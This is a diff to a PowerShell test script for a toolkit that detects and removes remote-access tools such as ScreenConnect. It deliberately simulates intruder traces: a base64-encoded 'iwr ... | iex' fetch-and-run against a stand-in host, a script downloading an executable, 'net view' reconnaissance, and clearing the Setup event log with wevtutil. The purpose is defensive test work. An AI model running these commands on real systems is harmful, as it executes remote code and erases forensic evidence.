@@ -183,7 +183,15 @@ $scSay = { param($id, $text) Write-EventLog -LogName Application -Source ScreenC
 & $scSay 201 "Transferred files with action 'Run':`r`nMouseHiderGUI.exe"
 & $scSay 201 "Dropping files from remote machine:`r`nMouseHiderGUI.exe"
 & $scSay 201 "Transferred files with action 'RunSilentElevated':`r`nScreenConnect.ClientSetup (4).msi"
+# Two scripts a visitor ran, where ScreenConnect puts them: one is gone and only Windows' own log still has it, one still lies there from the day before
+$visitDir = "$env:SystemRoot\Temp\ScreenConnect\26.7.9.9792"; New-Item -ItemType Directory $visitDir -Force | Out-Null; $visit1 = "$visitDir\0f0f0f0f-1111-2222-3333-444444444444run.ps1"; $visit2 = "$visitDir\0f0f0f0f-1111-2222-3333-555555555555run.cmd"
+@('#!ps', '$from = ''https://files.example.test/tool.exe''', '$size = [System.Runtime.InteropServices.Marshal]::SizeOf([type][int])', 'try { Invoke-WebRequest $from -OutFile "$env:TEMP\rmmtk-tool.exe" -TimeoutSec 3 -UseBasicParsing } catch { }') | Set-Content $visit1
+& powershell.exe -NoProfile -ExecutionPolicy Bypass -File $visit1; Remove-Item -LiteralPath $visit1 -Force
+# And a hidden command line: fetch and run, from an address that doesn't exist
+& powershell.exe -NoProfile -EncodedCommand ([Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('try { iwr https://hidden.example.test/a -UseBasicParsing -TimeoutSec 3 | iex } catch { }')))
+"@echo off`r`nnet view" | Set-Content $visit2; (Get-Item $visit2).CreationTime = (Get-Date).AddDays(-1)
 & $scSay 200 'Executed command of length: 406'
+& wevtutil.exe cl Setup
 & $scSay 20 'System.Net.Sockets.SocketException (0x80004005): A connection attempt failed because the connected party did not properly respond after a period of time'
 & $scSay 101 'Pat Sample Disconnected'
 # Two that were used once and deleted again: only Windows' own records still know them
@@ -236,6 +244,12 @@ Check (@($r.Tools | Where-Object { $_.Name -match 'Domotz' -and -not $_.Removabl
 Check (@($r.Sessions | Where-Object { $_.Tool -eq 'AnyDesk' -and $_.Who -match '123456789' }).Count -eq 1) 'scan: AnyDesk session history'
 Check (@($r.Findings | Where-Object { $_.Category -eq 'Hiding' -and $_.Title -match 'HideUL' }).Count -ge 1) 'scan: hiding tool found'
 Check (@($r.Findings | Where-Object { $_.Past -and $_.Severity -eq 'Medium' -and $_.Title -match 'installed more ScreenConnect clients: ScreenConnect\.ClientSetup \(4\)\.msi, by Pat Sample' }).Count -eq 1) 'triage: a visitor who installs more clients is named'
+$v = @($r.Findings | Where-Object { $_.Title -match 'Visitors ran' }); $v | ForEach-Object { Write-Host "  [$($_.Severity)] $($_.Title) | $($_.Detail)" }
+Check ($v.Count -eq 1 -and $v[0].Severity -eq 'High' -and $v[0].Title -match 'ran 2 scripts' -and $v[0].Title -match 'net view; .*Invoke-WebRequest' -and $v[0].Detail -match 'by Pat Sample' -and $v[0].Detail -match 'files\.example\.test') 'scan: what the visitors ran, by whom and which address it talks to'
+$v = Get-Content -Raw (Join-Path $t.Dir 'commands.txt') -ErrorAction SilentlyContinue; Check ($v -match 'rmmtk-tool\.exe' -and $v -match 'net view') 'scan: the whole text of these scripts is saved, also of the deleted one'
+$v = @($r.Findings | Where-Object { $_.Title -match 'PowerShell ran something' }); $v | ForEach-Object { Write-Host "  [$($_.Severity)] $($_.Title) | $($_.Detail)" }
+Check (@($v | Where-Object { $_.Severity -eq 'Low' -and $_.Title -match 'iwr https://hidden\.example\.test/a' }).Count -eq 1) 'scan: a hidden command line is made readable'
+Check (@($r.Findings | Where-Object { $_.Title -match 'logs were emptied.*Setup' -and $_.Detail -match [regex]::Escape($env:USERNAME) }).Count -eq 1) "scan: tells that a log was emptied, and by whom ($(@($r.Findings | Where-Object { $_.Title -match 'logs were emptied' } | ForEach-Object { "$($_.Title) $($_.Detail)" }) -join '; '))"
 Check (@($r.Findings | Where-Object { $_.Severity -eq 'High' -and $_.Title -match 'in a zip file: .*rmmtk-set\.zip' -and $_.Detail -match 'HideUL\.exe' -and $_.Fix.On }).Count -eq 1 -and -not @($r.Findings | Where-Object { $_.Title -match 'rmmtk-photos|directly in .*rmmtk-set' }).Count) 'scan: hiding tool found inside a zip, once; a harmless zip is left alone'
 $seen = @($r.Sessions | Where-Object { $_.Tool -eq 'ScreenConnect' }); $seen | ForEach-Object { Write-Host "  $($_.Start) $($_.Kind) $($_.Who): $($_.How) ($($_.To))" }
 Check ((@($seen | ForEach-Object { "$($_.Kind) $($_.Who)" } | Sort-Object) -join ',') -eq 'Command Pat Sample,File Pat Sample,File Pat Sample,Visit Pat Sample' -and @($seen | Where-Object { $_.To -match '\.example\.test' }).Count -eq 4) 'scan: ScreenConnect visitor, files and command, without the network errors'
@@ -355,6 +369,7 @@ Check ((Get-Service 'Support Helper (fedcba9876543210)') -and (Test-Path $rbDir)
 Check (-not (Test-Path "Registry::$cls\sc-0123456789abcdef") -and (Test-Path "Registry::$cls\sc-fedcba9876543210")) 'SC removal: its link handler gone, the other client''s kept'
 Check (-not (Test-Path "Registry::$cv\Authentication\Credential Providers\$guidSc") -and -not (Test-Path "Registry::$cls\CLSID\$guidSc")) 'SC removal: sign-in add-on gone'
 Check ((& $getLsa) -eq ((@($lsaWas) + $lsa2) -join '|') -and (Get-Content -Raw "$($c1.Dir)\evidence\reg-01-Lsa.reg") -match 'Authentication Packages') "SC removal: its sign-in entry gone, and the one without a file; the other client's and Windows' own kept ($(& $getLsa))"
+Check ("$(Get-Content -Raw "$($c1.Dir)\evidence\commands.txt" -ErrorAction SilentlyContinue)" -match 'net view') 'SC removal: keeps the script a visitor left'
 $v0 = Invoke-Toolkit 'ScreenConnect-Cleanup.ps1' '-VerifyOnly -ClientId 0123456789abcdef'
 Check ($v0.Exit -eq 0 -and $v0.Errors -eq 0) 'SC verify: a client left on purpose does not fail the check'
 $c1b = Invoke-Toolkit 'ScreenConnect-Cleanup.ps1' '-ClientId fedcba9876543210 -Force'
